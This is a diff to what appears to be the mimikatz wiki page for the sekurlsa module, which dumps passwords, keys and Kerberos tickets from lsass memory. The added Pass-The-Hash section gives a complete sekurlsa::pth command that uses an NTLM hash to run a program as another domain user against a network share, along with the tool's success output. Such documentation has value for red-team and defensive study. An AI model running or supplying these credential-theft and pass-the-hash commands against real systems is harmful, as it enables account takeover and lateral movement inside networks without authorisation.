@@ -1,5 +1,7 @@
 This module extracts passwords, keys, pin code, tickets from the memory of `lsass` (`Local Security Authority Subsystem Service`)  
-_the process by default, or minidump!_ (see: [howto ~ get passwords by memory dump](howto-~-get-passwords-by-memory-dump) for minidump or other dumps instructions)
+_the process by default, or a minidump of it!_ (see: [howto ~ get passwords by memory dump](howto-~-get-passwords-by-memory-dump) for minidump or other dumps instructions)
+
+When working with `lsass` process, `mimikatz` needs some rights.
 
 > Commands: [logonpasswords](#logonpasswords), [pth](#pth), [tickets](#tickets), [dpapi](#dpapi), [minidump](#minidump), [process](#process), [searchpasswords](#searchpasswords), [msv](#msv), [wdigest](#wdigest), [kerberos](#kerberos), [tspkg](#tspkg), [livessp](#livessp), [ssp](#ssp), [credman](#credman)
 
@@ -45,6 +47,20 @@ SID               : S-1-5-21-2044528444-627255920-3055224092-1000
 ```
 
 ## pth
+> Pass-The-Hash
+
+```
+mimikatz # sekurlsa::pth /user:utilisateur /domain:chocolate /ntlm:8e3a18d453ec2450c321003772d678d5 /run:"cmd /k dir \\win81.chocolate.local\test\flag.txt"
+user    : utilisateur
+domain  : chocolate
+NTLM    : 8e3a18d453ec2450c321003772d678d5
+Program : cmd /k dir \\win81.chocolate.local\test\flag.txt
+  |  PID  1828
+  |  TID  856
+  |  LUID 0 ; 3201168 (00000000:0030d890)
+  \_ Data copy @ 00000000004A6300 : OK !
+```
+
 ## tickets
 ## dpapi
 ## minidump
